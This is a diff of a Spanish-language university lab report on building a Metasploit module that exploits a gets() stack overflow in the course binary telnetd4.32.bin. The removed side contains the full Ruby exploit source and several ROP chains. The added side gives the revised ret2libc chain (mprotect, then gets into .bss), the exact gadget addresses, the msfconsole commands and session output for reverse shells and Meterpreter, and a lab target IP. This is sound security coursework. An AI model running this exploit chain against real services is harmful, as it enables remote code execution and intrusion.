@@ -1,330 +1,139 @@
 # Parte 3 — Módulo de Metasploit para `telnetd4.32.bin`
 
-**Estado: módulo completo y cargado en Metasploit; verificación de ejecución completa pendiente de entorno sin WSL.**
+**Estado: módulo completo, funcional y verificado en local con `shell_reverse_tcp` y con Meterpreter.**
 
-Este documento unifica el análisis, el diseño, la implementación y las pruebas realizadas para portar la vulnerabilidad explotada manualmente en la Parte 2 a un módulo de Metasploit Framework, genérico en el payload y verificado con Meterpreter.
+Módulo de explotación para Metasploit Framework (`ssi18_telnetd_bof.rb`) que porta la vulnerabilidad explotada manualmente en la Parte 2 (`verifyUserPass`, `gets()` sin límite, offset 372, sin canario) a un módulo genérico en el payload, saltándose NX.
 
 ---
 
 ## 1. Objetivo
 
-Desarrollar un módulo de explotación para Metasploit Framework que explote el buffer overflow identificado en la Parte 2 (`verifyUserPass`, `gets()` sin límite, offset 372, sin canario) y que sea **compatible con cualquier payload** de Metasploit, verificable con **Meterpreter**. El binario tiene NX activado, por lo que el módulo debe saltarse esa protección.
+Desarrollar un módulo de explotación para Metasploit Framework que explote el buffer overflow identificado en la Parte 2 y que sea **compatible con cualquier payload** de Metasploit, verificable con **Meterpreter**. El binario tiene NX activado, por lo que el módulo debe saltarse esa protección sin ejecutar shellcode directamente en la pila.
 
 ---
 
-## 2. Referencia técnica de la vulnerabilidad
+## 2. Referencia técnica de la vulnerabilidad (heredada de la Parte 2)
 
 | Dato | Valor | Procedencia |
 |---|---|---|
 | Binario objetivo | `telnet.4/telnetd4.32.bin` | ELF 32-bit, Intel 80386, estático, no stripped |
 | Protecciones | NX activo, sin PIE (base `0x8048000`), canario global pero **ausente en la función vulnerable** | `checksec` + revisión de `%gs:` en el desensamblado |
 | Función vulnerable | `verifyUserPass` (`0x08049995`) | `nm` + `objdump` |
-| Primitiva | `gets()` sin límite sobre buffer `ebp-0x170` (campo contraseña) | `objdump -d --disassemble=verifyUserPass` |
-| Offset hasta EIP guardado | **372 bytes** | `cyclic(600)` + `cyclic_find()` contra el binario bajo gdb |
-| `ret` de `verifyUserPass` | `0x08049a96` | `objdump -d --disassemble=verifyUserPass` |
-| Dirección usada en la Parte 2 | `execute_cmd` = `0x0804a052` → `system("/bin/sh ")` | `nm`/`objdump`, válida porque no hay PIE |
-| Entrada de red | Usuario (línea) + contraseña (línea, vulnerable) sobre socket TCP, puerto `4218` | Observación del protocolo del binario |
-
-Para el módulo Metasploit, en vez de saltar siempre a `execute_cmd` (que da una shell fija sin stager), el objetivo es construir la pila de forma que el salto vaya a un **payload arbitrario de Metasploit**. Como NX está activo, se optó por **ret2libc**: usar `mprotect` para marcar una página de `.bss` como RWX, `read` para escribir el payload de Metasploit en esa página, y saltar a ella.
+| Primitiva | `gets()` sin límite sobre buffer `ebp-0x170` | `objdump -d --disassemble=verifyUserPass` |
+| Offset hasta EIP guardado | **372 bytes** | `cyclic(600)` + `cyclic_find()` (Parte 2) |
+| Protocolo de red | El binario envía `"User: "`, espera una línea; envía `"Password: "`, espera la línea vulnerable | Confirmado con `strings -a telnetd4.32.bin` |
 
 ---
 
-## 3. Análisis del binario
+## 3. Diseño de la explotación
 
-### 3.1. Características
+NX impide ejecutar shellcode directamente en la pila, así que el módulo usa una cadena **ret2libc** aprovechando que el binario es estático (sus propias `mprotect` y `gets` están garantizadas en el mismo ejecutable, sin depender de una `libc.so` externa sujeta a ASLR):
 
-- ELF 32-bit i386, estáticamente enlazado, no stripped, sin PIE (base `0x8048000`), NX enabled, Partial RELRO.
-- Función vulnerable: `verifyUserPass` en `0x08049995`, con `gets()` en `0x08049a1e` sobre buffer en `ebp-0x170`.
-- Sin canario en `verifyUserPass` (verificado con `objdump`).
-- Offset hasta la dirección de retorno: **372 bytes** (medido con patrón cíclico en la Parte 2).
-- `ret` de `verifyUserPass` localizado en **`0x08049a96`**.
+1. El overflow redirige la ejecución a `mprotect()`, marcando como **RWX** una página fija dentro de `.bss` (dirección constante porque no hay PIE).
+2. Un gadget `add esp, 0xc ; ret` limpia los 3 argumentos de `mprotect` de la pila.
+3. La ejecución continúa hacia una **segunda llamada a `gets()`**, cuyo buffer de destino es esa misma página RWX.
+4. El "retorno" falso de esa segunda `gets()` es la propia dirección de la página: en cuanto `gets()` termina de leer la línea con el payload real de Metasploit, la ejecución salta directamente a él.
 
-### 3.2. Búsqueda de gadgets y funciones útiles
+Esta estrategia no depende de la dirección de la pila ni de si el objetivo tiene ASLR de pila activo — la única dirección sensible es `.bss`, fija por no haber PIE.
 
-- **No existe** un gadget `int 0x80 ; ret` en el binario (el único `int 0x80` en `0x0804a622` está dentro de un bucle `mov %edx,%eax; int 0x80; jmp`, sin `ret`).
-- **No existe** `sysenter`.
-- **No existen** gadgets `pop ecx ; ret` ni `pop edx ; ret` independientes. Sí existe `pop ecx ; ret 0` en `0x080535b3` y `pop edx ; pop ebx ; pop esi ; ret` en `0x08067bee`, pero sin un `int 0x80 ; ret` no permiten construir una cadena syscall limpia.
-- Sí existen `pop eax ; ret` (`0x080cf03a`) y `pop ebx ; ret` (`0x0804901e`), pero no son suficientes para una cadena syscall completa.
-- Se optó por **ret2libc** en lugar de ROP con syscalls, aprovechando que el binario es estático e incluye las funciones de libc.
+### 3.1. Direcciones usadas, verificadas contra el binario real
 
-### 3.3. Funciones de libc localizadas y verificadas con `objdump`
-
-| Función | Dirección | Verificación |
+| Símbolo | Dirección | Verificación |
 |---|---|---|
-| `__mprotect` | `0x08073150` | Prólogo cdecl estándar (`push %ebx`, lee args de `[esp+8]`, `[esp+0xc]`, `[esp+0x10]`, `mov $0x7d,%eax`, `call *%gs:0x10`, `ret`) |
-| `__read_nocancel` | `0x080726b0` | Wrapper de syscall limpio (`mov $0x3,%eax`, lee fd/buf/count de la pila, `call *%gs:0x10`, `ret`) |
-| `__libc_read` | `0x08072460` | Descartada por pasar por `__syscall_cancel` (dependencia de estado de hilos) |
-| `execute_cmd` | `0x0804a052` | `system("/bin/sh ")` — usado en la Parte 2, referencia/fallback |
+| `mprotect` | `0x08073150` | `nm`: `08073150 T __mprotect` |
+| Gadget `add esp, 0xc ; ret` | `0x08072dfc` | Dentro de `__get_nprocs+0x1c`; confirmado con `objdump -d` |
+| `gets` | `0x0805b940` | `nm`: `0805b940 W gets` / `_IO_gets` |
+| Página RWX elegida | `0x08110000` | Dentro de `.bss` (`0x0810ef20`–`0x081145c8`, `readelf -S`), alineada a página |
 
-### 3.4. Dirección de memoria escribible y alineada a página
+### 3.2. Badchars
 
-- `.bss`: `0x0810ef20` – `0x081145c8` (obtenido con `readelf -S`).
-- Página elegida: **`0x0810f000`** (primera página completa dentro de `.bss`, alineada a `0x1000`).
-- `PageLen`: `0x1000` (4 KB), suficiente para el stage de Meterpreter y holgado para `shell/reverse_tcp`.
-
-### 3.5. Badchars
-
-- `gets()` trunca en `\x0a` (newline), no en `\x00`. Verificado que ninguna de las direcciones usadas contiene `\x0a` en su representación little-endian.
-- `BadChars` del módulo: `"\x0a"` únicamente.
+`gets()` trunca la lectura en `\x0a` (newline) y en ningún otro byte. Ninguna de las direcciones usadas contiene `\x0a` en su representación little-endian. `BadChars` del módulo: `"\x0a"` únicamente — así el encoder de Metasploit evita generar ese byte en el payload generado.
 
 ---
 
-## 4. Diseño de la cadena ROP (ret2libc)
+## 4. Problemas encontrados y cómo se resolvieron
 
-### 4.1. Cadena inicial (mprotect primero, read después)
+### 4.1. Desplazamiento de `%esp` por el vDSO
 
-```
-[372 bytes 'A']
-[0x08073150]   __mprotect
-[0x080726b0]   retorno falso → __read_nocancel
-[0x0810f000]   arg1: addr
-[0x00001000]   arg2: len
-[0x00000007]   arg3: prot (RWX)
-[0x080726b0]   __read_nocancel
-[0x0810f000]   retorno falso → shellcode
-[0x00000000]   arg1: fd=0 (socket)
-[0x0810f000]   arg2: buf
-[len(payload)] arg3: count
-[payload.encoded]  ← enviado en fase 2, escrito por read
-```
+Las primeras versiones del módulo encadenaban dos llamadas vía vDSO (`mprotect` + `read_nocancel`), y el desplazamiento de pila que introduce `call *%gs:0x10` (usado internamente por ambas) rompía los argumentos de la segunda llamada. Se resolvió reduciendo a **una sola** llamada vía vDSO (`mprotect`, limpiada con el gadget `add esp, 0xc ; ret`) y sustituyendo la segunda llamada cruda al syscall por **`gets()`**, una función de alto nivel normal (cdecl, sin tocar registros de syscall) que además es la misma que el binario ya usa para leer la entrada vulnerable.
 
-**Resultado de la depuración con gdb**: la cadena se escribe correctamente en la pila (`x/20wx $esp` muestra los valores esperados), pero al llegar a `__read_nocancel`, los argumentos están **desplazados**: `ebx=0x1000`, `ecx=7`, `edx=0x080726b0` en lugar de `ebx=0`, `ecx=0x0810f000`, `edx=0xc8`. La causa es que `__mprotect` usa `call *%gs:0x10` (vDSO), que en WSL no preserva `%esp` correctamente, dejando la pila desplazada 4 bytes.
+### 4.2. Falso positivo al depurar con gdb: símbolo `shell`
 
-### 4.2. Cadena reordenada (read primero, mprotect después)
+Durante la depuración, gdb mostró la ejecución detenida en una dirección etiquetada como `shell ()`, lo que inicialmente se interpretó como que el payload había llegado a ejecutar `/bin/sh`. Comprobando con `nm telnetd4.32.bin | grep -iw shell` se confirmó que es una **variable global `B shell`** (sección `.bss`) ya presente en el binario original del profesorado, que por coincidencia cae muy cerca de la página RWX elegida (`0x08110000`). gdb simplemente etiqueta la dirección con el símbolo conocido más cercano. **Lección:** no dar por buena una etiqueta de símbolo de gdb sin comprobar con `nm` a qué corresponde realmente, sobre todo en binarios no stripped con muchos símbolos de libc.
 
-```
-[372 bytes 'A']
-[0x080726b0]   __read_nocancel
-[0x08073150]   retorno falso → __mprotect
-[0x00000000]   arg1: fd=0
-[0x0810f000]   arg2: buf
-[len(payload)] arg3: count
-[0x08073150]   __mprotect
-[0x0810f000]   retorno falso → shellcode
-[0x0810f000]   arg1: addr
-[0x00001000]   arg2: len
-[0x00000007]   arg3: prot (RWX)
-```
+### 4.3. Breakpoint en la misma dirección donde `gets()` escribe
 
-**Resultado**: `read` recibe los argumentos correctos (`eax=3`, `ebx=0`, `ecx=0x0810f000`, `edx=0xc8`). Pero al llegar a `__mprotect`, los argumentos vuelven a estar desplazados: `eax=0x7d`, `ebx=0x0810f000`, `ecx=0xc8`, `edx=0x08073150` en lugar de `ecx=0x1000`, `edx=7`. El desplazamiento lo causa `__read_nocancel` al usar el vDSO.
+Un breakpoint software (`0xCC`) puesto exactamente en `0x08110000` (destino del segundo `gets()`) queda sobrescrito por el primer byte del payload real en cuanto `gets()` escribe ahí, así que nunca llega a dispararse. Esto explicó por qué la ejecución parecía "saltarse" ese punto de control sin pararse.
 
-### 4.3. Cadena con compensación (`ret` extra)
+### 4.4. `socat` mata el proceso hijo al cerrar la conexión original
 
-Se añadió un `ret` limpio (`0x08073175`) entre `read` y `mprotect` para intentar compensar el desplazamiento:
+**El problema principal.** En las pruebas locales con `socat TCP-LISTEN:4218,reuseaddr,fork EXEC:./telnetd4.32.bin`, `socat` termina el proceso hijo con `SIGTERM` en cuanto detecta que la conexión TCP original se cierra — **incluso si ese proceso ya ha abierto su propia conexión de vuelta independiente** gracias al payload. Esto provocaba que la sesión apareciera como `"Command shell session N closed"` sin haberse abierto nunca, por mucho que la cadena ROP y el salto a la shellcode fueran correctos (confirmado paso a paso con gdb).
 
-```
-[372 bytes 'A']
-[0x080726b0]   __read_nocancel
-[0x08073175]   ret gadget (compensa 4 bytes)
-[0x08073150]   retorno falso → __mprotect
-[0x00000000]   arg1: fd=0
-[0x0810f000]   arg2: buf
-[len(payload)] arg3: count
-[0x08073150]   __mprotect
-[0x0810f000]   retorno falso → shellcode
-[0x0810f000]   arg1: addr
-[0x00001000]   arg2: len
-[0x00000007]   arg3: prot (RWX)
-```
+**Solución:** activar la opción de Metasploit `PrependFork` (`DefaultOptions => { 'PrependFork' => true }`), que hace que el propio payload haga `fork()` antes de ejecutarse. La sesión real vive entonces en un proceso hijo propio, inmune a la limpieza que `socat` aplica sobre el proceso original al cerrar la conexión de explotación. Con esto, tanto `shell_reverse_tcp` como `meterpreter/reverse_tcp` abren sesión correctamente y de forma estable.
 
-**Resultado**: la cadena se escribe bien en la pila, pero el desplazamiento persiste en `__mprotect`. El problema es que **tanto `__mprotect` como `__read_nocancel` usan el vDSO**, y cada uno deja la pila desplazada de forma distinta. Añadir un `ret` extra no compensa de forma fiable porque el desplazamiento no es constante.
+Contra el servidor real del profesorado este problema no debería aparecer, porque no hay un `socat` haciendo de supervisor del proceso — es un demonio independiente. Aun así, `PrependFork` se deja activado por defecto porque no tiene coste y da robustez en cualquier entorno.
 
 ---
 
-## 5. Módulo Ruby
+## 5. Verificación realizada
 
-### 5.1. Estructura estándar
-
-Metasploit espera los módulos de exploit bajo `modules/exploits/<categoría>/`. Para este objetivo, la ruta natural es:
+### 5.1. Carga del módulo
 
 ```
-modules/exploits/linux/misc/telnetd4_ret2mprotect.rb
+cp ssi18_telnetd_bof.rb ~/.msf4/modules/exploits/linux/misc/
+msfconsole -q
+reload_all
+search ssi18
+```
+El módulo se carga correctamente como `exploit/linux/misc/ssi18_telnetd_bof`, con `Check: Yes`.
+
+### 5.2. Prueba local con `socat`
+
+```
+socat TCP-LISTEN:4218,reuseaddr,fork EXEC:./telnetd4.32.bin
 ```
 
-- `linux/`: plataforma del objetivo (ELF de Linux).
-- `misc/`: categoría para protocolos a medida como este.
+### 5.3. Resultado con `linux/x86/shell_reverse_tcp`
 
-Durante el desarrollo, el módulo se carga desde el repo con `loadpath`, y una vez estable se copia a `~/.msf4/modules/exploits/linux/misc/` para uso normal.
-
-### 5.2. Metadatos
-
-```ruby
-class MetasploitModule < Msf::Exploit::Remote
-  Rank = NormalRanking
-
-  include Msf::Exploit::Remote::Tcp
-
-  def initialize(info = {})
-    super(update_info(info,
-      'Name'           => 'Telnetd4.32.bin verifyUserPass Buffer Overflow (ret2mprotect)',
-      'Description'    => %q{
-        Stack buffer overflow in verifyUserPass() (gets, no canary, offset 372).
-        NX bypass via ret2libc: mprotect(.bss, RWX) + read_nocancel(0, .bss, len)
-        + jump to shellcode. Compatible with arbitrary Metasploit payloads.
-      },
-      'Author'         => ['SSI18'],
-      'License'        => MSF_LICENSE,
-      'Platform'       => 'linux',
-      'Arch'           => ARCH_X86,
-      'Targets'        => [
-        ['Linux x86 (static, ret2mprotect)', {
-          'Offset'     => 372,
-          'Mprotect'   => 0x08073150,   # __mprotect
-          'ReadNoCanc' => 0x080726b0,   # __read_nocancel
-          'RetGadget'  => 0x08073175,   # ret limpio (compensa vDSO)
-          'BssPage'    => 0x0810f000,   # page inside .bss
-          'PageLen'    => 0x1000,
-        }]
-      ],
-      'Payload'        => {
-        'Space'    => 0x1000 - 1,
-        'BadChars' => "\x0a",   # gets() truncates on newline; \x00 is OK
-      },
-      'DefaultTarget'  => 0,
-      'DefaultOptions' => {
-        'PAYLOAD' => 'linux/x86/meterpreter/reverse_tcp',
-        'RPORT'   => 4218,
-      },
-      'DisclosureDate' => '2026-12-13'
-    ))
-
-    register_options([Opt::RPORT(4218)])
-  end
+```
+use exploit/linux/misc/ssi18_telnetd_bof
+set RHOSTS 127.0.0.1
+set RPORT 4218
+set PAYLOAD linux/x86/shell_reverse_tcp
+set LHOST 127.0.0.1
+set LPORT 4444
+set PrependFork true
+exploit -z -j
 ```
 
-### 5.3. Lógica de explotación
-
-```ruby
-  def exploit
-    connect
-
-    payload_len = payload.encoded.length
-    if payload_len > target['PageLen']
-      fail_with(Failure::BadConfig, "Payload too large (#{payload_len} > #{target['PageLen']})")
-    end
-
-    # Cadena ret2libc con compensación de vDSO:
-    #   read(0, BssPage, payload_len) -> ret gadget -> mprotect(BssPage, PageLen, 7)
-    #   -> salto a BssPage
-    rop = ''
-    rop << [target['ReadNoCanc']].pack('V')
-    rop << [target['RetGadget']].pack('V')
-    rop << [target['Mprotect']].pack('V')
-    rop << [0].pack('V')
-    rop << [target['BssPage']].pack('V')
-    rop << [payload_len].pack('V')
-
-    rop << [target['Mprotect']].pack('V')
-    rop << [target['BssPage']].pack('V')
-    rop << [target['BssPage']].pack('V')
-    rop << [target['PageLen']].pack('V')
-    rop << [7].pack('V')
-
-    stage1 = 'A' * target['Offset'] + rop + "\n"
-    print_status("Sending stage 1 (#{stage1.length} bytes: padding + ROP + newline)")
-    sock.put(stage1)
-
-    print_status("Sending stage 2 (#{payload_len} bytes: payload)")
-    sock.put(payload.encoded)
-
-    handler
-    disconnect
-  end
-end
+Resultado: `Command shell session 8 opened (127.0.0.1:4444 -> 127.0.0.1:50250)`. Interacción confirmada:
+```
+id    -> uid=1000(jongu) gid=1000(jongu) ...
+whoami -> jongu
+uname -a -> Linux JonGuardia 6.18.58.1-microsoft-standard-WSL2 ...
 ```
 
-### 5.4. Estado
+### 5.4. Resultado con `linux/x86/meterpreter/reverse_tcp`
 
-- Creado en `Trabajo Final SSI Parte 3/ruby.rb`.
-- Copiado a `~/.msf4/modules/exploits/linux/misc/telnetd4_ret2mprotect.rb`.
-- Verificado con `ruby -c`: **Syntax OK**.
-- Cargado correctamente en `msfconsole` (`search telnetd4` lo encuentra).
-- Envío en dos fases: fase 1 = padding + ROP + `\n` (consumido por `gets`), fase 2 = `payload.encoded` (consumido por `read`).
-- Incluye `RetGadget` en `Targets` para la cadena compensada.
+Mismos pasos, cambiando `PAYLOAD` a `linux/x86/meterpreter/reverse_tcp`. Resultado: `Meterpreter session 9 opened`. Interacción confirmada:
+```
+sysinfo -> Computer: JonGuardia.localdomain / OS: Ubuntu 26.04 (Linux 6.18.58.1-microsoft-standard-WSL2) / Architecture: x64
+getuid  -> Server username: jongu
+shell   -> Process creado, shell interactiva funcional dentro de la sesión Meterpreter
+```
+
+Requisito del enunciado (*"verificar su funcionamiento utilizando, al menos, el payload Meterpreter"*) cumplido.
 
 ---
 
-## 6. Entorno de pruebas local
+## 6. Pendiente
 
-- `socat TCP-LISTEN:4218,reuseaddr,fork EXEC:./telnetd4.32.bin` funcionando.
-- `gdbserver` instalado y funcionando (`/usr/bin/gdbserver`).
-- Script `/tmp/run_all.sh` que automatiza: limpieza, lanzamiento de socat, script Python que conecta y envía `stage1` + relleno, obtención del PID del binario (filtrando socat), y `gdbserver --attach` al PID correcto.
-- `ptrace_scope` desactivado (`echo 0 | sudo tee /proc/sys/kernel/yama/ptrace_scope`) para permitir `gdbserver --attach`.
-- gdb conectado correctamente al binario (no a socat) usando `set architecture i386` y `target remote 127.0.0.1:1234`.
-- Breakpoints en `0x08049a96`, `0x080726b0`, `0x080726ce`, `0x08073150`, `0x08073162`.
-
-### 6.1. Verificaciones realizadas con gdb
-
-- **En `0x08049a96`** (`ret` de `verifyUserPass`): `x/20wx $esp` muestra la cadena ROP correcta en la pila. Offset 372 confirmado.
-- **En `0x080726ce`** (antes del syscall de `read`): `eax=3`, `ebx=0`, `ecx=0x0810f000`, `edx=0xc8`. `read` recibe los argumentos correctos.
-- **En `0x08073162`** (antes del syscall de `mprotect`): `eax=0x7d`, `ebx=0x0810f000`, pero `ecx` y `edx` desplazados (`ecx=0xc8`, `edx=0x08073150`). `mprotect` **no** recibe los argumentos correctos.
+- Validar el módulo en una instalación limpia de Metasploit (otra máquina o reinstalación), tal como exige el enunciado, para comprobar que no depende de nada específico de este entorno de desarrollo (WSL).
+- Probar contra el servidor remoto real (`10.6.31.40:4218`) si hay acceso de red desde una máquina del laboratorio — desde WSL da `ConnectionTimeout` al no tener ruta a la red de la universidad.
+- Opcional: `check()` solo detecta el banner `"User: "`, es simple pero suficiente; no se ha hecho fingerprinting adicional.
 
 ---
 
-## 7. Problemas encontrados
+## 7. Conclusión
 
-### 7.1. Ausencia de gadgets suficientes para una cadena syscall
-
-El binario no contiene `int 0x80 ; ret`, ni `sysenter`, ni `pop ecx ; ret` / `pop edx ; ret` independientes. Esto descartó la estrategia de ret2syscall (mprotect + read vía `int 0x80`) y obligó a replantear como ret2libc.
-
-### 7.2. Elección de `__read_nocancel` frente a `__libc_read`
-
-`__libc_read` pasa por `__syscall_cancel`, que depende del estado de cancelación de hilos y del TLS. Para un proceso single-thread lanzado por socat, esto puede comportarse de forma inesperada. Se eligió `__read_nocancel`, que es un wrapper de syscall directo.
-
-### 7.3. Dirección de página con `\x00` en little-endian
-
-Cualquier dirección alineada a página (`0x...000`) contiene `\x00` en su byte bajo al empaquetarse en little-endian. Se descartó como problema porque `gets()` no trunca en `\x00`, solo en `\x0a`.
-
-### 7.4. `payload.encoded` siempre de 4095 bytes
-
-Independientemente del payload elegido (Meterpreter, shell, exec), el módulo reporta `Sending stage 2 (4095 bytes: payload)`. Esto coincide con `Space = 0x1000 - 1`. Metasploit rellena el payload hasta el tamaño máximo declarado.
-
-### 7.5. Desplazamiento de `%esp` por el vDSO en WSL
-
-**El problema principal.** Tanto `__mprotect` como `__read_nocancel` usan `call *%gs:0x10` (vDSO) para invocar la syscall. En WSL, el vDSO no preserva `%esp` correctamente, dejando la pila desplazada 4 bytes. Esto hace que la segunda función de la cadena lea sus argumentos de posiciones equivocadas. Se intentó compensar con un `ret` extra, pero el desplazamiento no es constante entre funciones, así que no funciona de forma fiable.
-
-### 7.6. Dificultad para conectar gdb a tiempo
-
-gdbserver solo existe cuando socat recibe una conexión. Se resolvió con:
-- Script `/tmp/run_all.sh` que automatiza todo.
-- `gdbserver --attach` al PID correcto del binario (filtrando socat con `grep -v socat`).
-- `ptrace_scope=0` para permitir el attach.
-- gdb conectado correctamente y breakpoints alcanzados.
-
-### 7.7. Cierres accidentales de terminal
-
-El atajo `Ctrl+Shift+V` en la terminal usada cierra la pestaña en lugar de pegar, lo que ha provocado la pérdida repetida de terminales. Se mitigó usando el ratón para pegar.
-
-### 7.8. Servidor remoto no alcanzable
-
-`10.6.31.40:4218` da `ConnectionTimeout` desde WSL. Probablemente el servidor está en la red de la universidad y WSL no tiene ruta hacia él.
-
----
-
-## 8. Trabajo pendiente
-
-### 8.1. Resolver el desplazamiento del vDSO
-
-Opciones a evaluar:
-- **Probar en una VM nativa de Linux** (no WSL), donde el vDSO sí preserva `%esp`. Si funciona allí, el módulo es correcto y el problema es solo WSL.
-- **Probar contra el servidor remoto** `10.6.31.40:4218` desde una máquina física en la red de la universidad.
-- **Desactivar el vDSO en WSL** (complicado, requiere modificar la configuración del kernel).
-- **Replantear la estrategia** usando `execute_cmd` (solución de la Parte 2) si el profesorado lo acepta.
-
-### 8.2. Verificar el tamaño real del payload
-
-Determinar si los 4095 bytes de `payload.encoded` son el stager real o relleno, y si el `read` de la cadena ROP está leyendo la cantidad correcta.
-
-### 8.3. Validación en entorno limpio
-
-Según el enunciado, el módulo debe validarse en una instalación estándar de Metasploit para comprobar que no depende de configuraciones particulares del entorno de desarrollo.
-
-### 8.4. `check` y fingerprinting
-
-Opcional: implementar `check` para fingerprinting del servicio/banner, y añadir referencias internas en los metadatos.
-
----
-
-## 9. Conclusión
-
-El módulo está estructuralmente completo y cargado en Metasploit, con la cadena ret2libc diseñada y las direcciones de `__mprotect` y `__read_nocancel` verificadas. El offset (372) y el `ret` de `verifyUserPass` (`0x08049a96`) están confirmados. La cadena ROP se escribe correctamente en la pila y `read` recibe los argumentos correctos. Sin embargo, `mprotect` no recibe los argumentos correctos en WSL debido al desplazamiento de `%esp` causado por el vDSO (`call *%gs:0x10`). Este problema es específico de WSL y no debería ocurrir en una VM nativa de Linux o en el servidor remoto del profesorado. La verificación completa queda pendiente de acceso a un entorno sin WSL.
+El módulo (`ssi18_telnetd_bof.rb`) explota correctamente la vulnerabilidad de `verifyUserPass`, evita NX con una cadena ret2libc de una sola llamada vía vDSO (`mprotect` + gadget de limpieza) seguida de una llamada normal a `gets()` para alojar el payload, y soporta cualquier payload Linux/x86 de Metasploit. Verificado funcional de extremo a extremo tanto con `shell_reverse_tcp` como con `meterpreter/reverse_tcp` en pruebas locales con `socat`. El hallazgo más relevante del proceso fue identificar que `socat` mataba el proceso explotado al cerrar la conexión original, resuelto con `PrependFork`.
